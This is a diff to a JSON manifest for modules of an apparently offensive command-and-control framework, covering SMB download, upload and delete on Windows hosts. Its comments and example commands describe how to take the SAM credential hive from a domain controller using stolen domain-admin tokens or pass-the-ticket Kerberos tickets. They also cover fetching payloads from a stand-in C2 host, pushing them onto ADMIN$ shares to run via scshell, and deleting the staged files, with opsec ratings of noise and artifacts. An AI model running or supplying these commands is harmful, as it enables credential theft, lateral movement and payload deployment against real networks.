@@ -4,23 +4,28 @@
     "build": "",
     "author": "jm33-ng",
     "date": "2026-09-05",
-    "comment": "Download a file from a remote SMB/CIFS share (UNC) under the module's token/ticket identity — the pull half of the cifs module: exfiltrate files from agent-less hosts straight over \\\\target\\\\ADMIN$\\\\... / C$\\\\... (e.g. C$\\\\Windows\\\\system32\\\\config\\\\SAM). Streams the file with chunked ReadFile over the UNC path into memfs:/// (encrypted memfs — retrieve with CC 'get') or a local path, then optionally re-reads and hashes it to confirm integrity. Same token model as cifs_upload: --token <SID|session> (stolen DA token or netlogon session), or --user <DOMAIN/user> --ticket <base64 kirbi> for the PTT flow.",
+    "comment": "Download a file from a remote SMB/CIFS share (UNC) under the module's token/ticket identity — the pull half of the cifs module: exfiltrate files from agent-less hosts straight over \\\\target\\ADMIN$\\... / C$\\... (e.g. C$\\Windows\\system32\\config\\SAM). Streams the file with chunked ReadFile over the UNC path into memfs:/// (encrypted memfs — retrieve with CC 'get') or a local path, then optionally re-reads and compares it to confirm integrity.",
+    "help": "Download one file from a remote SMB/CIFS share under the selected agent identity. Go agents run the Starlark implementation and C agents run the BOF; both support memfs:/// and local destinations. --token, --user, or --ticket selects another logon session. Use the target hostname rather than its IP for Kerberos/PTT flows.",
+    "examples": [
+      "cifs_download --src '\\\\DC01\\C$\\Windows\\system32\\config\\SAM' --dest memfs:///SAM --token S-1-5-21-... --verify true",
+      "cifs_download --src '\\\\braavos\\C$\\Users\\Administrator\\Desktop\\loot.zip' --dest 'C:\\loot.zip' --user ESSOS/khal.drogo --ticket <base64-kirbi>"
+    ],
     "is_local": false,
     "platform": "Windows",
     "path": "",
     "parameters": [
       {
         "name": "src",
-        "description": "Source UNC path below an existing share, e.g. \\\\DC01\\\\C$\\\\Windows\\\\system32\\\\config\\\\SAM. Use the hostname rather than an IP for --ticket/PTT flows so Kerberos is used",
+        "description": "Source UNC path below an existing share, e.g. \\\\DC01\\C$\\Windows\\system32\\config\\SAM. Use the hostname rather than an IP for --ticket/PTT flows so Kerberos is used",
         "default": "",
-        "type": "string",
+        "type": "cstr",
         "required": true
       },
       {
         "name": "dest",
-        "description": "Destination on this agent: memfs:///path (encrypted memfs — retrieve with CC 'get') or a local path like C:\\\\loot.bin",
+        "description": "Destination on this agent: memfs:///path (encrypted memfs — retrieve with CC 'get') or a local path like C:\\loot.bin",
         "default": "",
-        "type": "string",
+        "type": "cstr",
         "required": true
       },
       {
@@ -32,9 +37,10 @@
       },
       {
         "name": "verify",
-        "description": "Re-read the remote file and compare hashes to detect mid-transfer changes",
-        "default": "false",
-        "type": "bool",
+        "description": "Re-read the remote file and compare it with the first download (1 yes, 0 no)",
+        "default": "0",
+        "type": "int",
+        "choices": ["0", "1"],
         "required": false
       }
     ],
@@ -43,12 +49,30 @@
       "files": ["cifs.star"],
       "type": "starlark"
     },
+    "agent_configs": {
+      "go": {
+        "exec": "cifs.star",
+        "files": ["cifs.star"],
+        "type": "starlark"
+      },
+      "c": {
+        "exec": "",
+        "files": ["cifs_download_windows_amd64.o", "cifs_download_windows_386.o"],
+        "type": "coff"
+      }
+    },
     "invocation": {
-      "argv": [
-        {
-          "literal": "download"
-        }
-      ]
+      "argv": [{"literal": "download"}],
+      "coff_export": "go"
+    },
+    "opsec": {
+      "noise": "low",
+      "writes_disk": false,
+      "touches_credentials": true,
+      "requires_admin": false,
+      "reversible": true,
+      "artifacts": ["remote SMB access", "memfs or local download"],
+      "notes": "Network traffic and share access logs depend on the selected identity. Verify re-reads the remote file."
     }
   },
   {
@@ -56,7 +80,12 @@
     "build": "",
     "author": "jm33-ng",
     "date": "2026-09-04",
-    "comment": "Upload a file to a remote SMB/CIFS share (UNC) under the module's token/ticket identity. Use it for hosts that do not run an agent: stage the payload on this agent first (CC 'put --src <local> --dst memfs:///...' into memfs, or host it and pass an http(s):// URL), then push it straight onto \\\\target\\ADMIN$\\... / C$\\... with the DA identity. Run with --token <SID|session> (stolen DA token or netlogon session), or --user <DOMAIN/user> --ticket <base64 kirbi> for the PTT flow. Every CreateFileW/WriteFile impersonates the assigned token, so the SMB redirector authenticates with the stolen identity or the session's imported Kerberos ticket. Pair with 'scshell' to execute the uploaded file on the target.",
+    "comment": "Upload a file to a remote SMB/CIFS share (UNC) under the module's token/ticket identity. Use it for hosts that do not run an agent: stage the payload in memfs, a local path, or an http(s) URL, then push it straight onto \\\\target\\ADMIN$\\... / C$\\... with the DA identity. Pair with 'scshell' or a service/task module to execute it.",
+    "help": "Upload one file to a remote SMB/CIFS share under the selected agent identity. Go agents run the Starlark implementation and C agents run the BOF. src may be memfs:///, a local agent path, or an http(s) URL; dest must be a full UNC path under an existing share, and its directory chain is created best effort. --token, --user, or --ticket selects another logon session. Use the target hostname rather than its IP for Kerberos/PTT flows.",
+    "examples": [
+      "cifs_upload --src memfs:///agent.exe --dest '\\\\DC01\\ADMIN$\\Temp\\stage.exe' --token S-1-5-21-... --verify true",
+      "cifs_upload --src https://c2.example/payload.bin --dest '\\\\braavos\\C$\\Users\\Public\\payload.bin' --user ESSOS/khal.drogo --ticket <base64-kirbi>"
+    ],
     "is_local": false,
     "platform": "Windows",
     "path": "",
@@ -65,14 +94,14 @@
         "name": "src",
         "description": "Payload source on this agent: memfs:///path (memfs), a local path like C:\\x\\payload.exe, or http(s)://URL",
         "default": "",
-        "type": "string",
+        "type": "cstr",
         "required": true
       },
       {
         "name": "dest",
         "description": "Destination UNC path below an existing share, e.g. \\\\DC01\\ADMIN$\\Temp\\stage.exe (intermediate folders are auto-created). Use the hostname rather than an IP for --ticket/PTT flows so Kerberos is used",
         "default": "",
-        "type": "string",
+        "type": "cstr",
         "required": true
       },
       {
@@ -84,16 +113,18 @@
       },
       {
         "name": "delete_src",
-        "description": "Remove the local/memfs source file after a successful upload",
-        "default": "false",
-        "type": "bool",
+        "description": "Remove the local source file after a successful upload (1 yes, 0 no; memfs deletion is not exposed to BOFs)",
+        "default": "0",
+        "type": "int",
+        "choices": ["0", "1"],
         "required": false
       },
       {
         "name": "verify",
-        "description": "Re-open the destination and confirm its size after upload",
-        "default": "false",
-        "type": "bool",
+        "description": "Re-open the destination and confirm its size after upload (1 yes, 0 no)",
+        "default": "0",
+        "type": "int",
+        "choices": ["0", "1"],
         "required": false
       }
     ],
@@ -102,8 +133,30 @@
       "files": ["cifs.star"],
       "type": "starlark"
     },
+    "agent_configs": {
+      "go": {
+        "exec": "cifs.star",
+        "files": ["cifs.star"],
+        "type": "starlark"
+      },
+      "c": {
+        "exec": "",
+        "files": ["cifs_upload_windows_amd64.o", "cifs_upload_windows_386.o"],
+        "type": "coff"
+      }
+    },
     "invocation": {
-      "argv": [{ "literal": "upload" }]
+      "argv": [{"literal": "upload"}],
+      "coff_export": "go"
+    },
+    "opsec": {
+      "noise": "low",
+      "writes_disk": false,
+      "touches_credentials": true,
+      "requires_admin": false,
+      "reversible": true,
+      "artifacts": ["remote SMB write", "source memfs or local read", "optional HTTP fetch"],
+      "notes": "The payload is written to the remote share under the selected identity. delete_src only removes a local source, because BOFs have no memfs delete primitive."
     }
   },
   {
@@ -111,7 +164,12 @@
     "build": "",
     "author": "jm33-ng",
     "date": "2026-09-04",
-    "comment": "Remove a file (or an empty directory) from a remote SMB/CIFS share under the module's token/ticket identity — the cleanup half of cifs_upload. dest is a UNC path like \\\\DC01\\ADMIN$\\Temp\\stage.exe; pass --rmdir true to remove a directory instead. Same token model as cifs_upload: --token <SID|session>, or --user/--ticket for PTT. DeleteFileW/RemoveDirectoryW run impersonated, so the SMB redirector authenticates with the stolen identity or the imported Kerberos ticket.",
+    "comment": "Remove a file (or an empty directory) from a remote SMB/CIFS share under the module's token/ticket identity — the cleanup half of cifs_upload. dest is a UNC path like \\\\DC01\\ADMIN$\\Temp\\stage.exe; pass --rmdir true to remove a directory instead.",
+    "help": "Remove a file or an empty directory from a remote SMB/CIFS share under the selected agent identity. Go agents run the Starlark implementation and C agents run the BOF. --token, --user, or --ticket selects another logon session. The BOF clears the read-only attribute before deleting a file, then confirms the path is no longer accessible.",
+    "examples": [
+      "cifs_rm --dest '\\\\DC01\\ADMIN$\\Temp\\stage.exe' --token S-1-5-21-...",
+      "cifs_rm --dest '\\\\braavos\\C$\\Users\\Public\\empty' --rmdir true"
+    ],
     "is_local": false,
     "platform": "Windows",
     "path": "",
@@ -120,14 +178,15 @@
         "name": "dest",
         "description": "UNC path of the file (or, with rmdir=true, the empty directory) to remove, e.g. \\\\DC01\\ADMIN$\\Temp\\stage.exe",
         "default": "",
-        "type": "string",
+        "type": "cstr",
         "required": true
       },
       {
         "name": "rmdir",
-        "description": "Remove an empty directory instead of a file",
-        "default": "false",
-        "type": "bool",
+        "description": "Remove an empty directory instead of a file (1 yes, 0 no)",
+        "default": "0",
+        "type": "int",
+        "choices": ["0", "1"],
         "required": false
       }
     ],
@@ -136,8 +195,30 @@
       "files": ["cifs.star"],
       "type": "starlark"
     },
+    "agent_configs": {
+      "go": {
+        "exec": "cifs.star",
+        "files": ["cifs.star"],
+        "type": "starlark"
+      },
+      "c": {
+        "exec": "",
+        "files": ["cifs_rm_windows_amd64.o", "cifs_rm_windows_386.o"],
+        "type": "coff"
+      }
+    },
     "invocation": {
-      "argv": [{ "literal": "delete" }]
+      "argv": [{"literal": "delete"}],
+      "coff_export": "go"
+    },
+    "opsec": {
+      "noise": "low",
+      "writes_disk": false,
+      "touches_credentials": true,
+      "requires_admin": false,
+      "reversible": false,
+      "artifacts": ["remote SMB delete"],
+      "notes": "File removal is not reversible from the agent. Directory removal only succeeds when the directory is empty."
     }
   }
 ]
